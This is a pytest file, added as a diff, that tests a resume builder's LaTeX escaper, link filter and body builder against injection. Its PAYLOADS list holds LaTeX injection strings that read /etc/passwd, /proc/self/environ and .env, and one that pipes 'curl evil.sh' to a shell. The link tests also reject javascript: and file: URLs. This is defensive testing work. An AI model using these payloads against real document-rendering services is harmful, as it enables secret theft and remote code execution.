@@ -1,0 +1,174 @@
+"""The backend's escaper, link handling and body builder (src/backend/latex.py).
+
+The injection payloads are the ones in docs/security/README.md ("The attack"), plus the variants that
+payloads usually come in. Every one must come out as literal text.
+"""
+
+import re
+
+import pytest
+
+from backend.latex import BODY_TEMPLATES, build_body, dates, href, tex_escape, tex_text
+from backend.schemas import ResumeContent
+
+PAYLOADS = [
+    r"\input{/etc/passwd}",
+    r"\immediate\write18{curl evil.sh | sh}",
+    r"\openin1=/proc/self/environ \read1 to\line",
+    r"\def\x{\x}\x",
+    r"^^5cinput{/etc/passwd}",
+    r"}\end{document}",
+    r"\input{../.env}",
+    r"\newread\f \openin\f=/etc/passwd \read\f to\l \message{\l}",
+]
+
+# the only LaTeX tex_escape is allowed to write: every one is a literal character
+SAFE = re.compile(
+    r"\\textbackslash\{\}|\\\{|\\\}|\\\$|\\&|\\#|\\%|\\_|\\textasciitilde\{\}|\\textasciicircum\{\}"
+)
+
+
+def assert_literal(text: str):
+    """No backslash, brace or dollar left once the safe escapes are taken out: nothing is a command."""
+    rest = SAFE.sub("", text)
+    assert "\\" not in rest and "{" not in rest and "}" not in rest and "$" not in rest, text
+
+
+@pytest.mark.parametrize("payload", PAYLOADS)
+def test_payloads_are_literal_text(payload):
+    assert_literal(tex_escape(payload))
+
+
+def test_input_payload_reads_as_text():
+    assert tex_escape(r"\input{/etc/passwd}") == r"\textbackslash{}input\{/etc/passwd\}"
+
+
+def test_every_special_character_is_escaped():
+    assert tex_escape("& % $ # _ { } ~ ^") == (
+        r"\& \% \$ \# \_ \{ \} \textasciitilde{} \textasciicircum{}"
+    )
+
+
+def test_unicode_punctuation_matches_the_frontend():
+    assert tex_escape("A–B —C ‘x’ “y” … → ≈ ≥ ≤ × ± °") == (
+        r"A--B ---C `x' ``y'' \ldots{} $\rightarrow$ $\approx$ $\geq$ $\leq$ \texttimes{} \textpm{} \textdegree{}"
+    )
+
+
+def test_control_characters_and_whitespace_are_collapsed():
+    assert tex_escape("a\x00b\x1f\tc\n\n d  ") == "ab c d"
+
+
+def test_single_pass_does_not_escape_its_own_output():
+    # a backslash becomes \textbackslash{}; the braces in that must not be escaped again
+    assert tex_escape("\\") == r"\textbackslash{}"
+
+
+def test_tex_text_keeps_paired_bold_italic_underline_only():
+    assert tex_text("<b>Led</b> the <i>team</i> with <u>care</u>") == (
+        r"\textbf{Led} the \textit{team} with \underline{care}"
+    )
+
+
+def test_tex_text_drops_every_tag_when_they_do_not_pair():
+    # toTex's rule: unpaired tags go, and the text inside is kept, escaped
+    assert tex_text("<b>half open") == "half open"
+    assert tex_text("a <b>x</b></i>") == "a x"
+
+
+def test_tex_text_escapes_payloads_inside_markup():
+    assert tex_text(r"<b>\input{/etc/passwd}</b>") == r"\textbf{\textbackslash{}input\{/etc/passwd\}}"
+
+
+@pytest.mark.parametrize("url,expected", [
+    ("https://example.com/a?b=1", "https://example.com/a?b=1"),
+    ("example.com", "https://example.com"),
+    ("mailto:ana@example.com", "mailto:ana@example.com"),
+    ("tel:+5511987654321", "tel:+5511987654321"),
+    ("https://example.com/#top", r"https://example.com/\#top"),
+    ("https://example.com/a_b%", r"https://example.com/a\_b\%"),
+    # encoded, then escaped like tex.ts does: the % of the encoding is written \%
+    ("https://example.com/a b", r"https://example.com/a\%20b"),
+    ("https://example.com/{x}", r"https://example.com/\%7Bx\%7D"),
+    ("https://example.com/\\input", r"https://example.com/\%5Cinput"),
+])
+def test_href_accepts_web_mail_and_phone_links(url, expected):
+    assert href(url) == expected
+
+
+@pytest.mark.parametrize("url", [
+    "javascript:alert(1)",
+    "data:text/html,hi",
+    "file:///etc/passwd",
+    "ftp://example.com/x",
+    "https:",
+    "https://[bad",
+    "",
+])
+def test_href_refuses_everything_else(url):
+    assert href(url) is None
+
+
+def test_dates_match_the_frontend_form():
+    assert dates("2025-02", None) == "February 2025 -- Present"
+    assert dates("2022-01", "2023-12") == "January 2022 -- December 2023"
+    assert dates(None, None) == ""
+
+
+def payload_content():
+    """A resume whose every text field carries a payload."""
+    p = PAYLOADS
+    return ResumeContent.model_validate({
+        "profile": {
+            "name": p[0], "profession": p[1], "summary": p[2], "email": "ana@example.com",
+            "phone": p[3], "address": p[4],
+            "links": [{"label": p[5], "url": "https://example.com/"}],
+        },
+        "entries": [
+            {"type": "professional", "title": p[0], "organization": p[1], "start": "2022-01", "end": None,
+             "location": p[2], "bullets": [p[3], p[4]], "hard_skills": [p[5]], "soft_skills": [p[6]]},
+            {"type": "project", "title": p[7], "organization": None, "start": None, "end": None,
+             "location": None, "bullets": [p[0]], "hard_skills": [p[1]], "soft_skills": []},
+            {"type": "education", "title": p[2], "organization": p[3], "start": "2019-01", "end": "2023-12",
+             "location": None, "bullets": [], "hard_skills": [], "soft_skills": []},
+            {"type": "certification", "title": p[4], "organization": p[5], "start": "2024-05", "end": None,
+             "location": None, "bullets": [], "hard_skills": [], "soft_skills": []},
+        ],
+    })
+
+
+def test_body_has_no_active_command_from_any_field():
+    body = build_body(payload_content())
+    # the only commands in the body are the ones build_body writes itself; strip them and check the rest
+    own = re.compile(
+        r"\\(resheader|ressection|role|textbf|textit|underline|href|item|begin|end|hfill|vspace|par|bullet)\b"
+        r"|\$\\bullet\$|\\\\|\\\}|\\\{|\$\\rightarrow\$|\$\\approx\$|\$\\geq\$|\$\\leq\$"
+        r"|\\texttimes\{\}|\\textpm\{\}|\\textdegree\{\}|\\ldots\{\}"
+    )
+    text = SAFE.sub("", body)
+    text = re.sub(r"\\href\{[^}]*\}", "", text)
+    stripped = own.sub("", text)
+    # what's left is letters, spaces, braces that close our own macros, and punctuation: no "\" anywhere
+    assert "\\" not in stripped, stripped
+    assert r"\textbackslash{}input\{/etc/passwd\}" in body
+
+
+def test_body_writes_the_sections_the_classic_template_expects():
+    body = build_body(payload_content())
+    assert body.startswith("\\resheader{")
+    for section in ("Experience", "Projects", "Education", "Certifications", "Technical Skills"):
+        assert f"\\ressection{{{section}}}" in body
+
+
+def test_body_only_for_templates_that_define_its_macros():
+    # classic and modern \input{common} and define \resheader and \ressection; the others don't
+    assert set(BODY_TEMPLATES) == {"classic", "modern"}
+    assert BODY_TEMPLATES["classic"] is build_body
+
+
+def test_empty_resume_has_only_the_header():
+    content = ResumeContent.model_validate({
+        "profile": {"name": "Ana", "email": "ana@example.com", "links": []}, "entries": [],
+    })
+    body = build_body(content)
+    assert "\\ressection" not in body and body.startswith("\\resheader{Ana}")
